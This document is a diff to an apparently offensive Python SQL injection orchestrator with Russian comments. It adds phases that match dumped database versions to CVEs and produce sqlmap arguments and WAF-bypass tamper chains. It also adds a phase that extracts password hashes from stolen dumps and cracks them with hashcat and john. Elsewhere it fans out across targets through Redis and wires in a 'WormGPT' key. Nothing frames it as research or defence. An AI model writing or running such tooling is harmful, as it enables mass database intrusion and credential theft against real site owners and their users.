@@ -249,6 +249,10 @@ class Report:
  sqlninja_output: str = ""
  errors: list = field(default_factory=list)
  exploit_data: dict = field(default_factory=dict)
+ # --- SQLO v4 (новые фазы; см. sqlo/core/models.py) ---
+ cve_matches: list = field(default_factory=list)   # п.13: применимые CVE
+ crack_summary: dict = field(default_factory=dict) # п.15: итог рассоливания
+ tools_state: dict = field(default_factory=dict)   # п.6: чек комплектации
 
  def to_json(self) -> str:
      return json.dumps(asdict(self), indent=2, ensure_ascii=False)
@@ -1431,6 +1435,109 @@ def _run_exploit_for_orch(orch, rep, args) -> None:
         else:
             log(f"[EXPLOIT] {f.dbms} не дал данных "
                 f"(errors={data['errors'][:2]})")
+
+
+# =============================================================================
+# SQLO v4: CVE-слой (п.13) + crack-оркестрация дампа (п.15)
+# =============================================================================
+
+def _sqlo_layer():
+    """Ленивый импорт пакета sqlo (stubs-safe: при отсутствии пакета фазы
+    просто пропускаются с записью в errors)."""
+    try:
+        from sqlo.core import compat
+        compat.ensure_path()
+        return True
+    except Exception:
+        return False
+
+
+def _run_cve_for_orch(rep, args) -> None:
+    """П.13: по извлечённой версии СУБД подобрать применимые CVE из
+    публичного фида (офлайн) + сетевой кэш, если включён --cve-net."""
+    if not getattr(args, "cve", True):
+        return
+    banner = ""
+    for dbms, entries in (rep.exploit_data or {}).items():
+        for e in entries:
+            if e.get("version"):
+                rep.dbms_detected = rep.dbms_detected \
+                    if rep.dbms_detected != "unknown" else dbms
+                banner = e["version"]
+                break
+        if banner:
+            break
+    if not banner and rep.findings:
+        banner = rep.dbms_detected or ""
+    try:
+        from sqlo.cve import CVEResolver
+    except Exception as e:
+        rep.errors.append(f"cve layer unavailable: {e}")
+        return
+    rv = CVEResolver(use_cache=True)
+    if getattr(args, "cve_net", False):
+        try:
+            rv.update(rep.dbms_detected if rep.dbms_detected != "unknown"
+                      else None)
+        except Exception as e:
+            log(f" [!] cve network refresh: {e}", console=False)
+    plan = rv.plan(rep.dbms_detected, banner,
+                   waf=rep.worm_waf_profile or None)
+    n_app = len(getattr(plan, "applicable", []))
+    # сериализуемый снимок плана (applicable/reference — dict'ы фида)
+    try:
+        rep.cve_matches = json.loads(json.dumps(
+            {"dbms": getattr(plan, "dbms", rep.dbms_detected),
+             "version": getattr(plan, "version", banner),
+             "applicable": getattr(plan, "applicable", []),
+             "reference": getattr(plan, "reference", []),
+             "sqlmap_args": getattr(plan, "sqlmap_args", []),
+             "tamper_chain": getattr(plan, "tamper_chain", []),
+             "waf_notes": getattr(plan, "waf_notes", [])},
+            ensure_ascii=False, default=str))
+    except Exception:
+        rep.cve_matches = {"applicable": [], "reference": []}
+    _sa = rep.cve_matches.get("sqlmap_args", [])
+    log(f"[CVE] {rep.dbms_detected} ver={banner[:30]!r}: "
+        f"применимых {n_app}, справочных "
+        f"{len(rep.cve_matches.get('reference', []))}. "
+        f"Реком. аргументы: {' '.join(_sa[:4]) if _sa else '—'}")
+
+
+def _run_crack_for_orch(rep, args) -> None:
+    """П.15: дамп -> извлечение хэшей -> identify -> lookup -> hashcat/john.
+    Итог в rep.crack_summary (+ JSON в crack_work/crack_summary.json)."""
+    if not getattr(args, "crack", True):
+        return
+    if not rep.exploit_data:
+        return
+    try:
+        from sqlo.crack import CrackOrchestrator
+    except Exception as e:
+        rep.errors.append(f"crack layer unavailable: {e}")
+        return
+    co = CrackOrchestrator(workdir=getattr(args, "crack_dir", "crack_work"),
+                           wordlist=getattr(args, "wordlist", ""),
+                           run_tools=not getattr(args, "no_crack_run", False),
+                           tool_timeout=getattr(args, "crack_timeout", 120.0))
+    try:
+        summary = co.execute(rep.exploit_data)
+    except Exception as e:
+        log(f"[CRACK] упал: {e}")
+        rep.errors.append(f"crack: {e}")
+        return
+    rep.crack_summary = {k: v for k, v in summary.items()
+                         if k != "jobs"}
+    rep.crack_summary["jobs_sample"] = summary.get("jobs", [])[:50]
+    log(f"[CRACK] хэшей: {summary['total_hashes']}, "
+        f"опознано: {summary['identified']}, "
+        f"вскрыто lookup: {summary['cracked_lookup']}, "
+        f"инструментами: {summary['cracked_tools']} "
+        f"(итого {summary['cracked_total']}); "
+        f"отчёт: {summary.get('summary_path', '?')}")
+    if summary.get("pending_commands"):
+        log(f"[CRACK] команд для офлайн-прогона: "
+            f"{len(summary['pending_commands'])}")
 
 
 # =============================================================================
@@ -2890,8 +2997,48 @@ def save_html_report(reports: List[Report], path: str):
                         f"time={e.get('elapsed', '?')}s"
                     )
             exploit_html = "<br>".join(parts) if parts else "<i>—</i>"
+
+        # --- SQLO v4: CVE (п.13) и CRACK (п.15) ---
+        if rep.cve_matches:
+            appl = rep.cve_matches.get("applicable", []) \
+                if isinstance(rep.cve_matches, dict) else []
+            refs = rep.cve_matches.get("reference", []) \
+                if isinstance(rep.cve_matches, dict) else []
+            def _cv(c):
+                cid = html_mod.escape(str(c.get("cve", c)))
+                return (f"<code>{cid}</code> "
+                        f"({html_mod.escape(str(c.get('vector', '')))})")
+            cve_html = ("<b>Применимые:</b> " +
+                        ", ".join(_cv(c) for c in appl[:10]) if appl else "")
+            if refs:
+                cve_html += ("<br><b>Справочно:</b> " +
+                             ", ".join(_cv(c) for c in refs[:10]))
+            if isinstance(rep.cve_matches, dict) and \
+                    rep.cve_matches.get("sqlmap_args"):
+                cve_html += ("<br><b>Реком. sqlmap:</b> <code>" +
+                             html_mod.escape(
+                                 " ".join(rep.cve_matches["sqlmap_args"])) +
+                             "</code>")
+            cve_html = cve_html or "<i>—</i>"
         else:
-            exploit_html = "<i>—</i>"
+            cve_html = "<i>—</i>"
+
+        cs = rep.crack_summary or {}
+        if cs:
+            cmds = cs.get("pending_commands", []) or []
+            cmd_html = "".join(
+                f"<code>{html_mod.escape(' '.join(c))}</code><br>"
+                for c in cmds[:8])
+            crack_html = (
+                f"хэшей: {cs.get('total_hashes', 0)}, "
+                f"опознано: {cs.get('identified', 0)}, "
+                f"вскрыто: <b>{cs.get('cracked_total', 0)}</b> "
+                f"(lookup {cs.get('cracked_lookup', 0)} / "
+                f"tools {cs.get('cracked_tools', 0)})"
+                + (f"<br>Офлайн-команды:<br>{cmd_html}" if cmd_html else "")
+            )
+        else:
+            crack_html = "<i>—</i>"
 
         rows += (
             f"<tr><td><code>{html_mod.escape(rep.target)}</code></td>"
@@ -2900,6 +3047,8 @@ def save_html_report(reports: List[Report], path: str):
             f"<td>{worm_html}</td>"
             f"<td>{bh}</td>"
             f"<td>{exploit_html}</td>"
+            f"<td>{cve_html}</td>"
+            f"<td>{crack_html}</td>"
             f"<td>{findings_html}</td></tr>"
         )
 
@@ -2917,7 +3066,7 @@ def save_html_report(reports: List[Report], path: str):
 Целей: {len(reports)} | Инъекций: <b>{total}</b> |
 Ядро: {'C++' if HAS_CPP else 'Python'}</p>
 <table><tr><th>Target</th><th>Status</th><th>DBMS</th><th>WormGPT</th>
-<th>Бэкенды</th><th>Exploit</th><th>Findings</th></tr>
+<th>Бэкенды</th><th>Exploit</th><th>CVE</th><th>Crack</th><th>Findings</th></tr>
 {rows}</table></body></html>"""
     with open(path, "w", encoding="utf-8") as fp:
         fp.write(html)
@@ -3134,6 +3283,9 @@ def scan_target(args, url: str, idx: int, worm_key: str,
      status_mgr.set_active(idx, "exploit")
      try:
          _run_exploit_for_orch(orch, rep, args)
+         # SQLO v4: после дампа — CVE-подбор (п.13) и рассоливание (п.15)
+         _run_cve_for_orch(rep, args)
+         _run_crack_for_orch(rep, args)
          try:
              with open(report_path, "w", encoding="utf-8") as fp:
                  fp.write(rep.to_json())
@@ -3142,6 +3294,15 @@ def scan_target(args, url: str, idx: int, worm_key: str,
      except Exception as e:
          log(f"[!] exploit Ц{idx} упал: {e}")
          rep.errors.append(f"exploit: {e}")
+ elif rep.findings or rep.dbms_detected not in ("unknown", ""):
+     # без --exploit CVE-слой всё равно работает по баннеру детекта
+     try:
+         _run_cve_for_orch(rep, args)
+         if rep.cve_matches:
+             with open(report_path, "w", encoding="utf-8") as fp:
+                 fp.write(rep.to_json())
+     except Exception:
+         pass
 
  status_mgr.remove_active(idx)
 
@@ -3229,6 +3390,23 @@ def main():
  help="Макс. строк на колонку (default 3)")
  ap.add_argument("--exploit-max-len", type=int, default=200,
  help="Макс. длина строки при dump (default 200)")
+ # --- SQLO v4: CVE / crack / tools (п.6, 13, 15) ---
+ ap.add_argument("--no-cve", dest="cve", action="store_false",
+ help="Отключить подбор CVE по версии СУБД (п.13, вкл. по умолчанию)")
+ ap.add_argument("--cve-net", action="store_true",
+ help="Обновить CVE-кэш из публичных источников (NVD/OSV/GHSA)")
+ ap.add_argument("--no-crack", dest="crack", action="store_false",
+ help="Отключить рассоливание хэшей из дампа (п.15, вкл. с --exploit)")
+ ap.add_argument("--crack-dir", default="crack_work",
+ help="Каталог артефактов crack-слоя (default crack_work)")
+ ap.add_argument("--crack-timeout", type=float, default=120.0,
+ help="Таймаут hashcat/john на команду, сек (default 120)")
+ ap.add_argument("--no-crack-run", action="store_true",
+ help="Только построить команды hashcat/john, не запускать")
+ ap.add_argument("--wordlist", default="",
+ help="Словарь для crack-слоя (default: встроенный top-1k + rules)")
+ ap.add_argument("--check-tools", action="store_true",
+ help="Только проверить/установить комплект инструментов (п.6) и выйти")
  ap.add_argument("--redis", default="",
  help="Redis URL: режим ДИСПЕТЧЕРА (пуш целей в очередь)")
  ap.add_argument("--redis-worker", default="",
@@ -3249,6 +3427,37 @@ def main():
  retention_days=args.log_days)
  log(f"=== Запуск {datetime.datetime.now().isoformat()} "
  f"(v{__version__}, ядро: {'C++' if HAS_CPP else 'Python'}) ===")
+
+ # --- SQLO v4 (п.6): --check-tools — проверка/установка комплекта и выход;
+ #     на обычном старте — тихий чек без установки (не тормозим запуск) ---
+ if getattr(args, "check_tools", False):
+     try:
+         from sqlo.core import compat as _compat
+         _compat.ensure_path()
+         from sqlo.tools.deps import check_and_install
+     except Exception as e:
+         log(f"[-] tools-слой недоступен: {e}")
+         sys.exit(2)
+     final = check_and_install(interactive=True, status_cb=log)
+     log("=== Комплект инструментов ===")
+     for st in final:
+         mark = "+" if st["present"] else ("-" if st["core"] else "o")
+         log(f" [{mark}] {st['name']:<10} "
+             f"{st['version'] or ('ОТСУТСТВУЕТ' + (' — core!' if st['core'] and not st['present'] else ''))}")
+     sys.exit(0)
+ else:
+     try:
+         from sqlo.core import compat as _compat
+         _compat.ensure_path()
+         from sqlo.tools.deps import check_all, CORE_TOOLS
+         _ts = {s["name"]: s["present"]
+                for s in check_all(CORE_TOOLS)}
+         absent = [n for n, ok in _ts.items() if not ok]
+         if absent:
+             log("[i] Нет в PATH: " + ", ".join(absent) +
+                 " — часть фаз будет ограничена (`sqlo --check-tools` для установки)")
+     except Exception:
+         pass
 
  worm_key = args.worm_key or os.environ.get("WORMGPT_API_KEY", "")
  if args.worm and not args.worm_key:
